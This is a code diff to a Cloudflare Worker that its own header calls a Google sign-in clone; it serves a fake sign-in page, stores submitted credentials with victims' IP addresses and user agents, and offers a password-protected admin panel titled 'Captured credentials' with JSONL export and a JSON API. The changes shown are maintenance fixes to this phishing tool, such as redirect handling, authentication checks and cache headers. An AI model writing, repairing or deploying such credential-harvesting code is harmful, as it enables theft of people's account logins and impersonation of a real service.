@@ -1,10 +1,16 @@
 /**
  * Google sign-in clone - Cloudflare Worker
- * Serves pixel UI, captures credentials to KV, Basic-Auth admin panel.
+ * Serves the static UI from ASSETS, captures credentials to KV, Basic-Auth admin.
+ *
+ * Assets are fetched through a redirect-safe helper: with
+ * html_handling=auto-trailing-slash the assets layer answers /index.html with a
+ * 307 to /. Passing that 307 straight to the browser loops forever while
+ * run_worker_first is on, so redirects are followed internally here instead.
  */
 
 const CAPTURE_KEY = "captures";
 const MAX_CAPTURES = 400;
+const MAX_ASSET_HOPS = 3;
 
 function corsHeaders(origin) {
   return {
@@ -24,7 +30,7 @@ function json(data, status = 200, extra = {}) {
 function text(body, status = 200, extra = {}) {
   return new Response(body, {
     status,
-    headers: { "Content-Type": "text/plain", ...extra },
+    headers: { "Content-Type": "text/plain; charset=utf-8", ...extra },
   });
 }
 
@@ -49,7 +55,7 @@ async function parsePayload(request) {
       for (const [k, v] of form.entries()) src[k] = v;
     }
   } catch {
-    /* empty body */
+    /* empty or unparsable body */
   }
   const out = {};
   for (const [k, v] of Object.entries(src)) {
@@ -63,15 +69,15 @@ async function loadCaptures(env) {
   const raw = await env.CAPTURES.get(CAPTURE_KEY);
   if (!raw) return [];
   try {
-    return JSON.parse(raw);
+    const parsed = JSON.parse(raw);
+    return Array.isArray(parsed) ? parsed : [];
   } catch {
     return [];
   }
 }
 
 async function saveCaptures(env, records) {
-  const trimmed = records.slice(0, MAX_CAPTURES);
-  await env.CAPTURES.put(CAPTURE_KEY, JSON.stringify(trimmed));
+  await env.CAPTURES.put(CAPTURE_KEY, JSON.stringify(records.slice(0, MAX_CAPTURES)));
 }
 
 async function capture(env, request, kind, data) {
@@ -80,9 +86,7 @@ async function capture(env, request, kind, data) {
     kind,
     ip: clientIp(request),
     ua: (request.headers.get("User-Agent") || "").slice(0, 300),
-    data: Object.fromEntries(
-      Object.entries(data).filter(([, v]) => v !== "")
-    ),
+    data: Object.fromEntries(Object.entries(data).filter(([, v]) => v !== "")),
   };
   const list = await loadCaptures(env);
   list.unshift(record);
@@ -91,17 +95,18 @@ async function capture(env, request, kind, data) {
 }
 
 function timingSafeEqual(a, b) {
-  if (typeof a !== "string" || typeof b !== "string") return false;
   const enc = new TextEncoder();
-  const ba = enc.encode(a);
-  const bb = enc.encode(b);
-  if (ba.length !== bb.length) return false;
-  let out = 0;
-  for (let i = 0; i < ba.length; i++) out |= ba[i] ^ bb[i];
+  const ba = enc.encode(String(a ?? ""));
+  const bb = enc.encode(String(b ?? ""));
+  const len = Math.max(ba.length, bb.length);
+  let out = ba.length ^ bb.length;
+  for (let i = 0; i < len; i++) out |= (ba[i] || 0) ^ (bb[i] || 0);
   return out === 0;
 }
 
 function checkAuth(request, env) {
+  const expectPass = env.ADMIN_PASS || "";
+  if (!expectPass) return "missing-secret";
   const header = request.headers.get("Authorization") || "";
   if (!header.startsWith("Basic ")) return false;
   try {
@@ -111,18 +116,19 @@ function checkAuth(request, env) {
     const user = decoded.slice(0, idx);
     const pass = decoded.slice(idx + 1);
     const expectUser = env.ADMIN_USER || "admin";
-    const expectPass = env.ADMIN_PASS || "";
-    if (!expectPass) return false;
-    return timingSafeEqual(user, expectUser) && timingSafeEqual(pass, expectPass);
+    const ok = timingSafeEqual(user, expectUser) && timingSafeEqual(pass, expectPass);
+    return ok ? true : false;
   } catch {
     return false;
   }
 }
 
-function unauthorized() {
-  return text("Authentication required", 401, {
-    "WWW-Authenticate": 'Basic realm="Admin"',
-  });
+function unauthorized(reason) {
+  const body =
+    reason === "missing-secret"
+      ? "ADMIN_PASS is not set. Run: npx wrangler secret put ADMIN_PASS"
+      : "Authentication required";
+  return text(body, 401, { "WWW-Authenticate": 'Basic realm="Admin"' });
 }
 
 function escapeHtml(s) {
@@ -145,10 +151,7 @@ function renderAdmin(records) {
         const details =
           Object.entries(r.data || {})
             .filter(([, v]) => v != null && v !== "")
-            .map(
-              ([k, v]) =>
-                "<b>" + escapeHtml(k) + "</b>: " + escapeHtml(String(v))
-            )
+            .map(([k, v]) => "<b>" + escapeHtml(k) + "</b>: " + escapeHtml(String(v)))
             .join("<br>") || "<i>-</i>";
         return (
           "<tr>" +
@@ -163,64 +166,62 @@ function renderAdmin(records) {
       .join("");
   }
 
-  return "<!DOCTYPE html>\n" +
-"<html lang=\"en\">\n" +
-"<head>\n" +
-"<meta charset=\"utf-8\" />\n" +
-"<meta name=\"viewport\" content=\"width=device-width, initial-scale=1\" />\n" +
-"<meta http-equiv=\"refresh\" content=\"5\" />\n" +
-"<title>Admin log - captured credentials</title>\n" +
-"<style>\n" +
-"  :root { color-scheme: dark; }\n" +
-"  * { box-sizing: border-box; }\n" +
-"  body {\n" +
-"    margin: 0; padding: 24px;\n" +
-"    background: #0e0e0f; color: #e3e3e3;\n" +
-"    font: 14px/1.5 ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;\n" +
-"  }\n" +
-"  h1 { font-size: 18px; font-weight: 600; margin: 0 0 4px; }\n" +
-"  .meta { color: #9aa0a6; font-size: 12px; margin-bottom: 16px; }\n" +
-"  .bar { display: flex; gap: 10px; align-items: center; margin-bottom: 16px; flex-wrap: wrap; }\n" +
-"  button, a.btn {\n" +
-"    background: #1f1f20; color: #e3e3e3; border: 1px solid #444746;\n" +
-"    padding: 6px 14px; border-radius: 999px; font: inherit; font-size: 12px;\n" +
-"    cursor: pointer; text-decoration: none;\n" +
-"  }\n" +
-"  button:hover, a.btn:hover { border-color: #a8c7fa; color: #a8c7fa; }\n" +
-"  table { width: 100%; border-collapse: collapse; }\n" +
-"  th, td { text-align: left; padding: 8px 10px; border-bottom: 1px solid #2a2a2b; vertical-align: top; }\n" +
-"  th { font-size: 11px; text-transform: uppercase; letter-spacing: .06em; color: #9aa0a6; }\n" +
-"  .mono { font-family: inherit; word-break: break-word; }\n" +
-"  .ua { color: #8e918f; font-size: 11px; max-width: 260px; }\n" +
-"  .badge {\n" +
-"    display: inline-block; padding: 1px 8px; border-radius: 999px;\n" +
-"    background: #062e6f; color: #a8c7fa; font-size: 11px; white-space: nowrap;\n" +
-"  }\n" +
-"  .empty { color: #9aa0a6; text-align: center; padding: 32px 10px; }\n" +
-"  b { color: #a8c7fa; font-weight: 600; }\n" +
-"</style>\n" +
-"</head>\n" +
-"<body>\n" +
-"  <h1>Captured credentials</h1>\n" +
-"  <p class=\"meta\">\n" +
-"    " + records.length + " record(s) in KV &middot; auto-refresh every 5s\n" +
-"  </p>\n" +
-"  <div class=\"bar\">\n" +
-"    <form method=\"post\" action=\"/admin/clear\" style=\"margin:0;\">\n" +
-"      <button type=\"submit\">Clear list</button>\n" +
-"    </form>\n" +
-"    <a class=\"btn\" href=\"/admin/export\">Download JSONL</a>\n" +
-"    <a class=\"btn\" href=\"/admin/api/logs\">JSON API</a>\n" +
-"    <a class=\"btn\" href=\"/\">Open sign-in page</a>\n" +
-"  </div>\n" +
-"  <table>\n" +
-"    <thead>\n" +
-"      <tr><th>Time</th><th>Type</th><th>IP</th><th>Data</th><th>User agent</th></tr>\n" +
-"    </thead>\n" +
-"    <tbody>" + rows + "</tbody>\n" +
-"  </table>\n" +
-"</body>\n" +
-"</html>";
+  return `<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<meta http-equiv="refresh" content="5" />
+<title>Admin log - captured credentials</title>
+<style>
+  :root { color-scheme: dark; }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; padding: 24px;
+    background: #0e0e0f; color: #e3e3e3;
+    font: 14px/1.5 ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  }
+  h1 { font-size: 18px; font-weight: 600; margin: 0 0 4px; }
+  .meta { color: #9aa0a6; font-size: 12px; margin-bottom: 16px; }
+  .bar { display: flex; gap: 10px; align-items: center; margin-bottom: 16px; flex-wrap: wrap; }
+  button, a.btn {
+    background: #1f1f20; color: #e3e3e3; border: 1px solid #444746;
+    padding: 6px 14px; border-radius: 999px; font: inherit; font-size: 12px;
+    cursor: pointer; text-decoration: none;
+  }
+  button:hover, a.btn:hover { border-color: #a8c7fa; color: #a8c7fa; }
+  table { width: 100%; border-collapse: collapse; }
+  th, td { text-align: left; padding: 8px 10px; border-bottom: 1px solid #2a2a2b; vertical-align: top; }
+  th { font-size: 11px; text-transform: uppercase; letter-spacing: .06em; color: #9aa0a6; }
+  .mono { font-family: inherit; word-break: break-word; }
+  .ua { color: #8e918f; font-size: 11px; max-width: 260px; }
+  .badge {
+    display: inline-block; padding: 1px 8px; border-radius: 999px;
+    background: #062e6f; color: #a8c7fa; font-size: 11px; white-space: nowrap;
+  }
+  .empty { color: #9aa0a6; text-align: center; padding: 32px 10px; }
+  b { color: #a8c7fa; font-weight: 600; }
+</style>
+</head>
+<body>
+  <h1>Captured credentials</h1>
+  <p class="meta">${records.length} record(s) in KV &middot; auto-refresh every 5s</p>
+  <div class="bar">
+    <form method="post" action="/admin/clear" style="margin:0;">
+      <button type="submit">Clear list</button>
+    </form>
+    <a class="btn" href="/admin/export">Download JSONL</a>
+    <a class="btn" href="/admin/api/logs">JSON API</a>
+    <a class="btn" href="/">Open sign-in page</a>
+  </div>
+  <table>
+    <thead>
+      <tr><th>Time</th><th>Type</th><th>IP</th><th>Data</th><th>User agent</th></tr>
+    </thead>
+    <tbody>${rows}</tbody>
+  </table>
+</body>
+</html>`;
 }
 
 const API_MAP = {
@@ -259,6 +260,29 @@ const API_MAP = {
   }),
 };
 
+/** Fetch a static asset, resolving asset-layer redirects internally. */
+async function fetchAsset(env, request, targetUrl) {
+  const method = request.method === "HEAD" ? "HEAD" : "GET";
+  const go = (u) =>
+    env.ASSETS.fetch(
+      new Request(u.toString(), { method, headers: request.headers, redirect: "manual" })
+    );
+
+  let current = targetUrl;
+  let res = await go(current);
+
+  for (let hop = 0; hop < MAX_ASSET_HOPS; hop++) {
+    if (res.status < 300 || res.status >= 400) return res;
+    const location = res.headers.get("Location");
+    if (!location) return res;
+    const next = new URL(location, current);
+    if (next.pathname === current.pathname && next.search === current.search) return res;
+    current = next;
+    res = await go(current);
+  }
+  return res;
+}
+
 export default {
   async fetch(request, env, ctx) {
     const url = new URL(request.url);
@@ -286,13 +310,18 @@ export default {
     }
 
     if (path === "/admin" || path.startsWith("/admin/")) {
-      if (!checkAuth(request, env)) return unauthorized();
+      const auth = checkAuth(request, env);
+      if (auth !== true) return unauthorized(auth);
 
       if (path === "/admin" && request.method === "GET") {
         const records = await loadCaptures(env);
         return new Response(renderAdmin(records), {
           status: 200,
-          headers: { "Content-Type": "text/html; charset=utf-8", ...cors },
+          headers: {
+            "Content-Type": "text/html; charset=utf-8",
+            "Cache-Control": "no-store",
+            ...cors,
+          },
         });
       }
 
@@ -303,9 +332,7 @@ export default {
 
       if (path === "/admin/export" && request.method === "GET") {
         const records = await loadCaptures(env);
-        if (!records.length) {
-          return text("no capture file yet", 404, cors);
-        }
+        if (!records.length) return text("no capture file yet", 404, cors);
         const body = records.map((r) => JSON.stringify(r)).join("\n") + "\n";
         return new Response(body, {
           status: 200,
@@ -319,22 +346,26 @@ export default {
 
       if (path === "/admin/api/logs" && request.method === "GET") {
         const records = await loadCaptures(env);
-        return json({ records }, 200, cors);
+        return json({ records }, 200, { ...cors, "Cache-Control": "no-store" });
       }
 
       return text("Not found", 404, cors);
     }
 
     if (env.ASSETS) {
-      let assetReq = request;
-      if (path === "/" || path === "") {
-        assetReq = new Request(new URL("/index.html", url), request);
+      let asset = await fetchAsset(env, request, url);
+
+      // /index.html can be the only entry point depending on html_handling.
+      if (asset.status === 404 && (path === "/" || path === "")) {
+        asset = await fetchAsset(env, request, new URL("/index.html", url));
       }
-      const asset = await env.ASSETS.fetch(assetReq);
+
       if (asset.status !== 404) {
         const headers = new Headers(asset.headers);
         for (const [k, v] of Object.entries(cors)) headers.set(k, v);
-        return new Response(asset.body, { status: asset.status, headers });
+        headers.set("X-Content-Type-Options", "nosniff");
+        const body = asset.status === 304 || asset.status === 204 ? null : asset.body;
+        return new Response(body, { status: asset.status, headers });
       }
     }
 
